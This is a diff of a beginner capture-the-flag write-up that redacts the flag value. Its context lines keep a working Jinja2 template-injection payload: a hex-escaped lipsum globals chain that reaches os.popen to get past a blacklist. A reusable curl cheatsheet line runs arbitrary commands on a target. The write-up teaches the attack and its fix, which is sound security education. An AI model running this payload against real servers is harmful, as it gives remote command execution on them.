@@ -215,7 +215,7 @@ curl -s -m 12 --data-urlencode 'name={{lipsum["\x5f\x5fglobals\x5f\x5f"]["\x6f\x
 Expected output (trimmed):
 
 ```html
-<h2>Hello, safctf{42dd8c3f359acdfc9b4250f4864ffc35}! Did you find the suspects yet?</h2>
+<h2>Hello, safctf{REDACTED}! Did you find the suspects yet?</h2>
 ```
 
 **What to look for:** the `safctf{...}` value — that is the flag.
@@ -235,7 +235,7 @@ Expected output (trimmed):
 The flag is printed by `cat /app/templates/flag.txt` inside the greeting:
 
 ```
-safctf{42dd8c3f359acdfc9b4250f4864ffc35}
+safctf{REDACTED}
 ```
 
 ## 7. Why This Works (Beginner Explanation)
@@ -286,6 +286,6 @@ blacklist; it is never rendering user input as a template at all.
 - Subscript access (`obj["attr"]`) can replace filtered attribute access (`obj.attr`).
 - Cheatsheet:
   `curl -s --data-urlencode 'name={{lipsum["\x5f\x5fglobals\x5f\x5f"]["\x6f\x73"].popen("<cmd>").read()}}' http://TARGET/`
-- **Flag:** `safctf{42dd8c3f359acdfc9b4250f4864ffc35}`
+- **Flag:** `safctf{REDACTED}`
 
 Blacklists rarely survive a curious beginner with an escape table in hand — nice work.
